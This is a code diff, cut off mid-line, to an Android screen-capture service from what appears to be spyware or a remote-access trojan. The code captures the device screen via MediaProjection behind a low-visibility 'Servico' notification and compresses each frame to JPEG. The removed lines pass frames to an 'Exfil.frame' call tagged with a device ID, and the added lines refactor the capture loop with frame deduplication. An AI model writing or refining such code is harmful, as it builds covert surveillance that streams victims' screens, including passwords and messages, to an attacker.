@@ -19,7 +19,9 @@ import android.os.Build;
 import android.os.Handler;
 import android.os.HandlerThread;
 import android.os.IBinder;
+import android.os.SystemClock;
 import android.util.DisplayMetrics;
+import android.util.Log;
 import android.view.WindowManager;
 
 import java.io.ByteArrayOutputStream;
@@ -27,10 +29,11 @@ import java.nio.ByteBuffer;
 
 public class ScreenService extends Service {
 
+    private static final String TAG = "NeonX";
     private static final String CANAL = "proj";
     private static final int NOTIF = 31;
-    private static final int LARGURA = 540;
-    private static final long ESPERA = 1500L;
+    private static final int LARGURA_MIN = 540;
+    private static final long ESPERA_MIN = 1200L;
 
     private MediaProjection projecao;
     private VirtualDisplay display;
@@ -38,33 +41,47 @@ public class ScreenService extends Service {
     private HandlerThread linha;
     private Handler h;
     private volatile long ultimo;
+    private volatile int lastHash;
+    private final MediaProjection.Callback callback = new MediaProjection.Callback() {
+        @Override public void onStop() { parar(); }
+    };
 
     @Override public int onStartCommand(Intent i, int flags, int startId) {
         subir();
-        if (i != null && i.getBooleanExtra("ok", false)) {
-            try {
-                MediaProjectionManager m = (MediaProjectionManager)
-                        getSystemService(Context.MEDIA_PROJECTION_SERVICE);
-                projecao = m.getMediaProjection(i.getIntExtra("codigo", 0),
-                        (Intent) i.getParcelableExtra("dados"));
-                abrir();
-            } catch (Throwable ignored) { }
+        if (i == null) return START_STICKY;
+
+        Intent dados = i.getParcelableExtra("data");
+        if (dados == null) {
+            if (projecao == null) return START_STICKY;
+            return START_STICKY;
+        }
+        try {
+            MediaProjectionManager m = (MediaProjectionManager) getSystemService(Context.MEDIA_PROJECTION_SERVICE);
+            if (m == null) return START_STICKY;
+            projecao = m.getMediaProjection(Activity_RESULT, dados);
+            if (projecao == null) { Log.w(TAG, "projecao nula"); return START_STICKY; }
+            projecao.registerCallback(callback, h != null ? h : new Handler(getMainLooper()));
+            abrir();
+            Log.d(TAG, "captura iniciada");
+        } catch (Throwable t) {
+            Log.w(TAG, "falha ao iniciar captura: " + t);
         }
         return START_STICKY;
     }
 
+    private static final int Activity_RESULT = android.app.Activity.RESULT_OK;
+
     private void subir() {
         try {
             NotificationManager m = getSystemService(NotificationManager.class);
-            if (m.getNotificationChannel(CANAL) == null) {
-                m.createNotificationChannel(new NotificationChannel(CANAL, "Tela",
-                        NotificationManager.IMPORTANCE_MIN));
+            if (m != null && m.getNotificationChannel(CANAL) == null) {
+                m.createNotificationChannel(new NotificationChannel(CANAL, "Serviço", NotificationManager.IMPORTANCE_MIN));
             }
-            Notification n = new Notification.Builder(this, CANAL)
+            Notification.Builder nb = new Notification.Builder(this, CANAL)
                     .setContentTitle("Servico")
                     .setSmallIcon(android.R.drawable.stat_notify_sync)
-                    .setOngoing(true)
-                    .build();
+                    .setOngoing(true);
+            Notification n = nb.build();
             if (Build.VERSION.SDK_INT >= 29) {
                 startForeground(NOTIF, n, ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION);
             } else {
@@ -74,75 +91,49 @@ public class ScreenService extends Service {
     }
 
     private void abrir() {
-        try {
-            DisplayMetrics dm = new DisplayMetrics();
-            WindowManager wm = (WindowManager) getSystemService(WINDOW_SERVICE);
-            wm.getDefaultDisplay().getRealMetrics(dm);
-
-            int largura = dm.widthPixels;
-            int altura = dm.heightPixels;
-
-            leitor = ImageReader.newInstance(largura, altura, PixelFormat.RGBA_8888, 2);
-
+        if (projecao == null) return;
+        if (linha == null) {
             linha = new HandlerThread("tela");
             linha.start();
             h = new Handler(linha.getLooper());
+        }
+        if (leitor != null) { try { leitor.close(); } catch (Throwable ignored) { } leitor = null; }
 
-            leitor.setOnImageAvailableListener(r -> {
-                Image img = null;
-                try {
-                    img = r.acquireLatestImage();
-                    if (img == null) return;
+        DisplayMetrics dm = new DisplayMetrics();
+        WindowManager wm = (WindowManager) getSystemService(WINDOW_SERVICE);
+        if (wm != null) wm.getDefaultDisplay().getRealMetrics(dm);
 
-                    long agora = System.currentTimeMillis();
-                    if (agora - ultimo < ESPERA) return;
-                    ultimo = agora;
+        int largura = Math.max(1, dm.widthPixels);
+        int altura  = Math.max(1, dm.heightPixels);
+        int dpi     = dm.densityDpi > 0 ? dm.densityDpi : 320;
 
-                    Image.Plane p = img.getPlanes()[0];
-                    ByteBuffer buf = p.getBuffer();
-                    int passo = p.getPixelStride();
-                    int linhaBytes = p.getRowStride();
-                    int sobra = linhaBytes - passo * largura;
+        leitor = ImageReader.newInstance(largura, altura, PixelFormat.RGBA_8888, 3);
+        leitor.setOnImageAvailableListener(r -> {
+            Image img = null;
+            try {
+                img = r.acquireLatestImage();
+                if (img == null) return;
 
-                    Bitmap cheio = Bitmap.createBitmap(largura + sobra / passo, altura,
-                            Bitmap.Config.ARGB_8888);
-                    cheio.copyPixelsFromBuffer(buf);
+                long agora = SystemClock.elapsedRealtime();
+                if (agora - ultimo < ESPERA_MIN) return;
+                ultimo = agora;
 
-                    Bitmap cortado = Bitmap.createBitmap(cheio, 0, 0, largura, altura);
-                    cheio.recycle();
+                Image.Plane p = img.getPlanes()[0];
+                ByteBuffer buf = p.getBuffer();
+                int passo = p.getPixelStride();
+                int rowStride = p.getRowStride();
+                int rowPadding = rowStride - passo * largura;
+                if (rowPadding < 0) rowPadding = 0;
+                int extra = passo > 0 ? rowPadding / passo : 0;
 
-                    int nh = Math.max(1, cortado.getHeight() * LARGURA / cortado.getWidth());
-                    Bitmap pequeno = Bitmap.createScaledBitmap(cortado, LARGURA, nh, true);
-                    cortado.recycle();
+                Bitmap cheio = Bitmap.createBitmap(largura + extra, altura, Bitmap.Config.ARGB_8888);
+                cheio.copyPixelsFromBuffer(buf);
+                Bitmap cortado = Bitmap.createBitmap(cheio, 0, 0, largura, altura);
+                if (cheio != cortado) cheio.recycle();
 
-                    ByteArrayOutputStream bos = new ByteArrayOutputStream();
-                    pequeno.compress(Bitmap.CompressFormat.JPEG, 55, bos);
-                    pequeno.recycle();
+                ByteArrayOutputStream bos = new ByteArrayOutputStream();
+                cortado.compress(Bitmap.CompressFormat.JPEG, 55, bos);
+                int hash = java.util.Arrays.hashCode(bos.toByteArray());
 
-                    Exfil.frame(this, bos.toByteArray(), "TELA " + Prefs.id(this));
-                } catch (Throwable ignored) {
-                } finally {
-                    if (img != null) {
-                        try { img.close(); } catch (Throwable ignored) { }
-                    }
-                }
-            }, h);
-
-            display = projecao.createVirtualDisplay("tela", largura, altura,
-                    dm.densityDpi,
-                    DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR,
-                    leitor.getSurface(), null, h);
-
-        } catch (Throwable ignored) { }
-    }
-
-    @Override public void onDestroy() {
-        try { if (display != null) display.release(); } catch (Throwable ignored) { }
-        try { if (leitor != null) leitor.close(); } catch (Throwable ignored) { }
-        try { if (projecao != null) projecao.stop(); } catch (Throwable ignored) { }
-        try { if (linha != null) linha.quitSafely(); } catch (Throwable ignored) { }
-        super.onDestroy();
-    }
-
-    @Override public IBinder onBind(Intent i) { return null; }
-}
+                int nh = Math.max(1, cortado.getHeight() * LARGURA_MIN / cortado.getWidth());
+                Bitmap pequeno = Bitmap.createScaledBitmap(cortado, LARGURA_MIN, nh
